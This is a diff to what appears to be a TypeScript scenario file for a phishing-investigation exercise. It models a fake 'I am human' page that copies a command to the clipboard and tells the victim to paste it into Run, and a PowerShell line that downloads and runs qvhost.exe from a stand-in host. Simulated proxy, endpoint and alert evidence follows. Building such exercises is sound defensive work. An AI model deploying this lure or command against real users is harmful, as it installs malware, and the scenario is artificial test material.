@@ -13,6 +13,8 @@ const ALBUM = `https://${HOST}/a/7Rk2Pq/album`;
 const PHOTO1 = `https://${HOST}/a/7Rk2Pq/p/01.jpg`;
 const PHOTO2 = `https://${HOST}/a/7Rk2Pq/p/02.jpg`;
 const RID = "07e285c080561cda";
+/** Wave O: the button fetches the copied text and the steps from the page's own server at click time, as kits do, so the source holds neither. */
+const CHECK = `https://${HOST}/a/7Rk2Pq/check?rid=${RID}`;
 const INFO = `https://www.velquard.net/check-info?rid=${RID}`;
 const NEXT = "pelmora-cdn.com";
 const HTA = `https://${NEXT}/v/482913`;
@@ -23,6 +25,7 @@ const PS_CMD =
   " -OutFile $env:APPDATA\\qv.zip; Expand-Archive $env:APPDATA\\qv.zip $env:APPDATA\\Qorvelt; & $env:APPDATA\\Qorvelt\\qvhost.exe\"";
 const ZIP_SHA = "c91a341bd88164f2c329dab54f49b0878a45440927f9f9f982dca2c6af48880f";
 const EXE_SHA = "2a9a37321b295be418a67057f8d7724de8ea89374a87e599ac079b458ee58021";
+const EXE_SHA1 = "6f1c0e92b4d87a35e0c2f9b1a7d43e58c96b20fd";
 const ZIP_BYTES = 3912604;
 const EXE_BYTES = 9846272;
 const BEACON = "203.0.113.32";
@@ -36,9 +39,9 @@ const NB2_IP = "10.31.4.27";
 const SID = "S-1-5-21-2847106395-1630742918-3391875260-1131";
 const RUNMRU = `HKEY_CURRENT_USER\\${SID}\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU`;
 const APPDATA = `C:\\Users\\${U}\\AppData\\Roaming`;
+const RUNKEY = `HKEY_CURRENT_USER\\${SID}\\Software\\Microsoft\\Windows\\CurrentVersion\\Run`;
 const EDGE_159 = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/159.0.0.0 Safari/537.36 Edg/159.0.0.0";
 const MSHTA_UA = "Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 10.0; Win64; x64; Trident/7.0; .NET4.0C; .NET4.0E)";
-const QV_UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64)";
 const PS_UA = "Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) WindowsPowerShell/5.1.26100.7462";
 
 const REF = "TS-7305-2281";
@@ -126,22 +129,15 @@ export const case_: PhishCase = {
   <p class="vq-small">Reference ID: ${RID}</p>
   <p class="vq-small">Performance and security by <a href="${INFO}" rel="noopener">Velquard</a></p>
 </main>
-<section class="vq-card" id="vq-steps" hidden>
-  <h2>Verification steps</h2>
-  <ol>
-    <li>Press the Windows key and R together</li>
-    <li>Press Ctrl and V</li>
-    <li>Press Enter</li>
-  </ol>
-  <p class="vq-small">Reference ID: ${RID}</p>
-</section>
 <script>
-const ref = "${RUN_TEXT}";
 document.getElementById("vq-box").addEventListener("click", function () {
-  navigator.clipboard.writeText(ref);
-  document.getElementById("vq-card").hidden = true;
-  document.getElementById("vq-steps").hidden = false;
-  setTimeout(function () { location.href = "/a/7Rk2Pq/album"; }, 30000);
+  fetch("/a/7Rk2Pq/check?rid=${RID}", { cache: "no-store" })
+    .then(function (r) { return r.json(); })
+    .then(function (d) {
+      navigator.clipboard.writeText(d.ref);
+      document.getElementById("vq-card").innerHTML = d.html;
+      setTimeout(function () { location.href = d.next; }, 30000);
+    });
 });
 </script>
 </body>
@@ -149,6 +145,7 @@ document.getElementById("vq-box").addEventListener("click", function () {
   },
   tools: {
     people: [
+      { user: "d.camacho", role: "Reservations agent, Funchal office (reported the page)" },
       { user: "l.freitas", role: "Reservations agent, Funchal office" },
     ],
     urls: [
@@ -159,15 +156,16 @@ document.getElementById("vq-box").addEventListener("click", function () {
         httpRequests: [
           { method: "GET", url: PAGE, status: 200, note: "text/html, 5,906 bytes; Server: nginx/1.24.0; cache-control: no-store" },
           { method: "GET", url: ICON, status: 200, note: "image/x-icon, 894 bytes; Server: nginx/1.24.0" },
-          { method: "GET", url: ALBUM, status: 200, note: "text/html, 7.4 KB; Server: nginx/1.24.0; sent 30 s after the sandbox pressed 'I am human'" },
-          { method: "GET", url: PHOTO1, status: 200, note: "image/jpeg, 180 KB" },
-          { method: "GET", url: PHOTO2, status: 200, note: "image/jpeg, 160 KB" },
+          { method: "GET", url: CHECK, status: 200, note: "application/json, 318 bytes; Server: nginx/1.24.0; cache-control: no-store; sent when the sandbox pressed 'I am human'" },
+          { method: "GET", url: ALBUM, status: 200, note: "text/html, 7,388 bytes; Server: nginx/1.24.0; sent 30 s after the sandbox pressed 'I am human'" },
+          { method: "GET", url: PHOTO1, status: 200, note: "image/jpeg, 184,318 bytes" },
+          { method: "GET", url: PHOTO2, status: 200, note: "image/jpeg, 163,781 bytes" },
         ],
         screenshotNote:
           `First screen (HTTP 200): the host name ${HOST}, 'Before the page opens, we check that this visit comes from a person.', 'Checking your browser before you continue', a dark 'I am human' button, 'Reference ID: ${RID}' and 'Performance and security by Velquard'. ` +
-          "The sandbox pressed 'I am human'. Requests sent on the click: 0. The card was replaced by a panel 'Verification steps': '1. Press the Windows key and R together. 2. Press Ctrl and V. 3. Press Enter.', with the same reference ID. " +
+          `The sandbox pressed 'I am human'. Requests sent on the click: 1 (GET /a/7Rk2Pq/check?rid=${RID}, answered with JSON fields ref, html and next). The card was then replaced by the html field: a panel 'Verification steps', '1. Press the Windows key and R together. 2. Press Ctrl and V. 3. Press Enter.', with the same reference ID. ` +
           "Thirty seconds later the page loaded /a/7Rk2Pq/album: two photos without text, a white folding shower seat on a tiled wall and an aluminium ramp over three steps at a front door. " +
-          `Browser API calls recorded in the session: fetch 0, crypto.subtle.digest 0, canvas toDataURL 0, form submit 0, navigator.clipboard 1 (writeText), document.execCommand 0. Clipboard at the end of the session: '${RUN_TEXT}'. ` +
+          `Browser API calls recorded in the session: fetch 1, crypto.subtle.digest 0, canvas toDataURL 0, form submit 0, navigator.clipboard 1 (writeText, the ref field of the JSON reply), document.execCommand 0. Clipboard at the end of the session: '${RUN_TEXT}'. ` +
           `Downloads: none. Processes started on the sandbox host outside the browser: none. Hosts contacted: ${HOST}.`,
       },
       {
@@ -183,7 +181,8 @@ document.getElementById("vq-box").addEventListener("click", function () {
         finalUrl: ZIP,
         httpRequests: [{ method: "GET", url: ZIP, status: 200, note: `application/zip; Content-Disposition: attachment; filename="qv.zip"; ${ZIP_BYTES.toLocaleString("en-US")} bytes; Server: nginx` }],
         screenshotNote:
-          `The response is a file download. The browser saved qv.zip (${ZIP_BYTES.toLocaleString("en-US")} bytes, SHA-256 ${ZIP_SHA}). Archive entries: qvhost.exe (${EXE_BYTES.toLocaleString("en-US")} bytes, SHA-256 ${EXE_SHA}). The sandbox browser does not run downloaded files.`,
+          `The response is a file download. The browser saved qv.zip (${ZIP_BYTES.toLocaleString("en-US")} bytes, SHA-256 ${ZIP_SHA}). Archive entries: qvhost.exe (${EXE_BYTES.toLocaleString("en-US")} bytes, SHA-256 ${EXE_SHA}, SHA-1 ${EXE_SHA1}). ` +
+          "Static read of qvhost.exe: PE32+ executable for x64, GUI subsystem, compiled 2026-12-02 14:31:07 UTC; certificate table (security directory) empty, so the file carries no Authenticode signature; version information CompanyName 'Qorvelt Software', FileDescription 'Qorvelt Host', ProductVersion 2.4.1.0. The sandbox browser does not run downloaded files.",
       },
       {
         url: INFO,
@@ -333,22 +332,27 @@ document.getElementById("vq-box").addEventListener("click", function () {
       { ip: "192.0.2.118", asn: "AS64723 (Tripsela Travel AB)", country: "Sweden", rdns: "mta-out-02.mail.tripsela.com", reputation: CLEAN },
     ],
     proxyTz: "WET (UTC+0)",
+    // Wave O (specialist R9): one proxy mode for this company. The gateway client tunnels every application's traffic;
+    // HTTPS to a named host is decrypted and logged per request, a TLS connection to a bare IP address is passed through
+    // and logged once per connection as CONNECT with no request details (no user agent). Byte counts include response headers.
+    proxySource: "Web proxy: cloud secure web gateway, client in tunnel mode on every managed laptop (HTTPS to named hosts is decrypted and logged per request; a TLS connection to a bare IP address is passed through and logged once per connection as CONNECT, without request details; received bytes include the response headers; endpoint events show the real destination address)",
     proxyLogs: [
-      { spot: "e1", time: "2026-12-08 08:47:21", user: U2, host: NB2, clientIp: NB2_IP, method: "GET", url: PAGE, status: 200, bytes: 5934, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
-      { spot: "e2", time: "2026-12-08 08:47:21", user: U2, host: NB2, clientIp: NB2_IP, method: "GET", url: ICON, status: 200, bytes: 894, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
-      { spot: "e3", time: "2026-12-08 08:53:18", user: U, host: NB, clientIp: NB_IP, method: "GET", url: PAGE, status: 200, bytes: 5921, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
-      { spot: "e4", time: "2026-12-08 08:53:18", user: U, host: NB, clientIp: NB_IP, method: "GET", url: ICON, status: 200, bytes: 894, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
-      { spot: "e5", time: "2026-12-08 08:53:53", user: U, host: NB, clientIp: NB_IP, method: "GET", url: HTA, status: 200, bytes: 2846, action: "allowed", userAgent: MSHTA_UA, category: "Newly Registered Domains" },
-      { spot: "e6", time: "2026-12-08 08:53:56", user: U, host: NB, clientIp: NB_IP, method: "GET", url: ZIP, status: 200, bytes: ZIP_BYTES, action: "allowed", userAgent: PS_UA, category: "Newly Registered Domains" },
+      { spot: "e1", time: "2026-12-08 08:47:21", user: U2, host: NB2, clientIp: NB2_IP, method: "GET", url: PAGE, status: 200, bytes: 6148, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
+      { spot: "e2", time: "2026-12-08 08:47:21", user: U2, host: NB2, clientIp: NB2_IP, method: "GET", url: ICON, status: 200, bytes: 1108, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
+      { spot: "e3", time: "2026-12-08 08:53:18", user: U, host: NB, clientIp: NB_IP, method: "GET", url: PAGE, status: 200, bytes: 6141, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
+      { spot: "e4", time: "2026-12-08 08:53:18", user: U, host: NB, clientIp: NB_IP, method: "GET", url: ICON, status: 200, bytes: 1104, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
+      { spot: "e39", time: "2026-12-08 08:53:31", user: U, host: NB, clientIp: NB_IP, method: "GET", url: CHECK, status: 200, bytes: 539, referer: PAGE, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
+      { spot: "e5", time: "2026-12-08 08:53:53", user: U, host: NB, clientIp: NB_IP, method: "GET", url: HTA, status: 200, bytes: 3064, action: "allowed", userAgent: MSHTA_UA, category: "Newly Registered Domains" },
+      { spot: "e6", time: "2026-12-08 08:53:56", user: U, host: NB, clientIp: NB_IP, method: "GET", url: ZIP, status: 200, bytes: ZIP_BYTES + 257, action: "allowed", userAgent: PS_UA, category: "Newly Registered Domains" },
       { spot: "e7", time: "2026-12-08 08:54:01", user: U, host: NB, clientIp: NB_IP, method: "GET", url: ALBUM, status: 200, bytes: 7604, referer: PAGE, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
       { spot: "e8", time: "2026-12-08 08:54:01", user: U, host: NB, clientIp: NB_IP, method: "GET", url: PHOTO1, status: 200, bytes: 184512, referer: ALBUM, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
       { spot: "e9", time: "2026-12-08 08:54:02", user: U, host: NB, clientIp: NB_IP, method: "GET", url: PHOTO2, status: 200, bytes: 163977, referer: ALBUM, action: "allowed", userAgent: EDGE_159, category: "Newly Registered Domains" },
-      { spot: "e10", time: "2026-12-08 08:54:03", user: U, host: NB, clientIp: NB_IP, method: "CONNECT", url: `${BEACON}:443`, status: 200, bytes: 4218, requestBytes: 1306, action: "allowed", userAgent: QV_UA, category: "Uncategorized" },
-      { spot: "e11", time: "2026-12-08 08:56:04", user: U, host: NB, clientIp: NB_IP, method: "CONNECT", url: `${BEACON}:443`, status: 200, bytes: 611, requestBytes: 498, action: "allowed", userAgent: QV_UA, category: "Uncategorized" },
-      { spot: "e12", time: "2026-12-08 08:58:05", user: U, host: NB, clientIp: NB_IP, method: "CONNECT", url: `${BEACON}:443`, status: 200, bytes: 607, requestBytes: 498, action: "allowed", userAgent: QV_UA, category: "Uncategorized" },
+      { spot: "e10", time: "2026-12-08 08:54:03", user: U, host: NB, clientIp: NB_IP, method: "CONNECT", url: `${BEACON}:443`, status: 200, bytes: 4218, requestBytes: 1306, action: "allowed", category: "Uncategorized" },
+      { spot: "e11", time: "2026-12-08 08:56:04", user: U, host: NB, clientIp: NB_IP, method: "CONNECT", url: `${BEACON}:443`, status: 200, bytes: 611, requestBytes: 498, action: "allowed", category: "Uncategorized" },
+      { spot: "e12", time: "2026-12-08 08:58:05", user: U, host: NB, clientIp: NB_IP, method: "CONNECT", url: `${BEACON}:443`, status: 200, bytes: 607, requestBytes: 498, action: "allowed", category: "Uncategorized" },
     ],
     endpointEvents: {
-      source: `Microsoft Defender for Endpoint: device timelines of ${NB} and ${NB2}, 2026-12-08 08:25 to 09:00, and RunMRU registry changes on both devices in the last 30 days (DeviceRegistryEvents)`,
+      source: `Microsoft Defender for Endpoint: device timelines of ${NB} and ${NB2}, 2026-12-08 08:25 to 09:50 (repeat connections of one process to one address after its first three are folded; Records counts them), and RunMRU registry changes on both devices in the last 30 days (DeviceRegistryEvents)`,
       tz: "WET (UTC+0)",
       rows: [
         { spot: "e13", time: "2026-11-19 10:12:44", host: NB, user: U, kind: "registry", action: "RegistryValueSet", process: "explorer.exe", registryKey: RUNMRU, registryValueName: "a", registryValueData: "\\\\fh-fs01\\Reservas\\1" },
@@ -368,8 +372,10 @@ document.getElementById("vq-box").addEventListener("click", function () {
         { spot: "e27", time: "2026-12-08 08:53:59", host: NB, user: U, kind: "file", action: "FileCreated", process: "powershell.exe", path: `${APPDATA}\\Qorvelt\\qvhost.exe`, sha256: EXE_SHA },
         { spot: "e28", time: "2026-12-08 08:54:00", host: NB, user: U, kind: "process", action: "ProcessCreated", process: "qvhost.exe", parent: "powershell.exe", commandLine: `"${APPDATA}\\Qorvelt\\qvhost.exe"`, path: `${APPDATA}\\Qorvelt\\qvhost.exe`, sha256: EXE_SHA },
         { spot: "e29", time: "2026-12-08 08:54:03", host: NB, user: U, kind: "network", action: "ConnectionSuccess", process: "qvhost.exe", remote: `${BEACON}:443` },
+        { spot: "e42", time: "2026-12-08 08:54:06", host: NB, user: U, kind: "registry", action: "RegistryValueSet", process: "qvhost.exe", registryKey: RUNKEY, registryValueName: "QorveltHost", registryValueData: `"${APPDATA}\\Qorvelt\\qvhost.exe" /bg` },
         { spot: "e30", time: "2026-12-08 08:56:04", host: NB, user: U, kind: "network", action: "ConnectionSuccess", process: "qvhost.exe", remote: `${BEACON}:443` },
         { spot: "e31", time: "2026-12-08 08:58:05", host: NB, user: U, kind: "network", action: "ConnectionSuccess", process: "qvhost.exe", remote: `${BEACON}:443` },
+        { spot: "e43", time: "2026-12-08 09:02:18", host: NB, user: U, kind: "process", action: "ProcessCreated", process: "EXCEL.EXE", parent: "explorer.exe", commandLine: "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE\" \"C:\\Users\\d.camacho\\Documents\\Reservas Dezembro 2026.xlsx\"" },
       ],
     },
     mailboxSearch: {
@@ -529,6 +535,65 @@ X-Microsoft-Antispam-Mailbox-Delivery:
           { k: "DeviceRegistryEvents | where RegistryKey has \"RunMRU\" (last 30 days)", v: "0 rows" },
           { k: "DeviceProcessEvents | where FileName in~ (\"mshta.exe\", \"powershell.exe\", \"pwsh.exe\", \"cmd.exe\", \"wscript.exe\")", v: "0 rows" },
           { k: "DeviceNetworkEvents | where RemoteIP in (\"203.0.113.31\", \"203.0.113.32\")", v: "0 rows" },
+        ],
+      },
+      // Wave O (tier3, specialist R9): the alerts an onboarded laptop raises for this chain (titles as Microsoft lists them for
+      // paste-and-run activity, "Think before you Click(Fix)", 21 August 2025), still unassigned when the user reported.
+      {
+        spot: "e40",
+        system: "Microsoft Defender XDR (alert queue)",
+        title: `Suspicious command in RunMRU registry, ${NB}`,
+        fields: [
+          { k: "Alert ID", v: "da639322072324417785_-1184093527" },
+          { k: "Severity", v: "Medium" },
+          { k: "Category", v: "Execution" },
+          { k: "Detection source", v: "EDR" },
+          { k: "Status", v: "New (unassigned)" },
+          { k: "First activity", v: "2026-12-08 08:53:52 (WET)" },
+          { k: "Generated", v: "2026-12-08 08:54:37 (WET)" },
+          { k: "Device", v: `${NB} (Windows 11, risk level Medium)` },
+          { k: "User", v: "d.camacho@folhara.com" },
+          { k: "Process", v: "explorer.exe, RegistryValueSet ...\\Explorer\\RunMRU, value b" },
+          { k: "MITRE ATT&CK", v: "T1204 User Execution; T1218.005 Mshta" },
+          { k: "Automated investigation", v: "Pending approval (device group: semi-automated)" },
+        ],
+      },
+      {
+        spot: "e41",
+        system: "Microsoft Defender XDR (alert queue)",
+        title: `Suspicious process executed PowerShell command, ${NB}`,
+        fields: [
+          { k: "Alert ID", v: "da639322072351093312_942716058" },
+          { k: "Severity", v: "Medium" },
+          { k: "Category", v: "Execution" },
+          { k: "Detection source", v: "EDR" },
+          { k: "Status", v: "New (unassigned)" },
+          { k: "First activity", v: "2026-12-08 08:53:55 (WET)" },
+          { k: "Generated", v: "2026-12-08 08:55:09 (WET)" },
+          { k: "Device", v: `${NB} (Windows 11, risk level Medium)` },
+          { k: "User", v: "d.camacho@folhara.com" },
+          { k: "Process", v: "powershell.exe -NoProfile -Command \"iwr ...qv.zip...; Expand-Archive ...; & ...\\Qorvelt\\qvhost.exe\", parent mshta.exe" },
+          { k: "MITRE ATT&CK", v: "T1059.001 PowerShell; T1105 Ingress Tool Transfer" },
+          { k: "Automated investigation", v: "Pending approval (device group: semi-automated)" },
+        ],
+      },
+      {
+        spot: "e44",
+        system: `Microsoft Defender for Endpoint (live response on ${NB}, 09:56)`,
+        title: "run sigcheck64.exe -a -h on qvhost.exe",
+        fields: [
+          { k: "File", v: `${APPDATA.toLowerCase()}\\qorvelt\\qvhost.exe` },
+          { k: "Verified", v: "Unsigned" },
+          { k: "Link date", v: "14:31 02/12/2026" },
+          { k: "Publisher", v: "n/a" },
+          { k: "Company", v: "Qorvelt Software" },
+          { k: "Description", v: "Qorvelt Host" },
+          { k: "Product", v: "Qorvelt Host" },
+          { k: "Prod version", v: "2.4.1.0" },
+          { k: "File version", v: "2.4.1.0" },
+          { k: "MachineType", v: "64-bit" },
+          { k: "SHA1", v: EXE_SHA1 },
+          { k: "SHA256", v: EXE_SHA },
         ],
       },
     ],
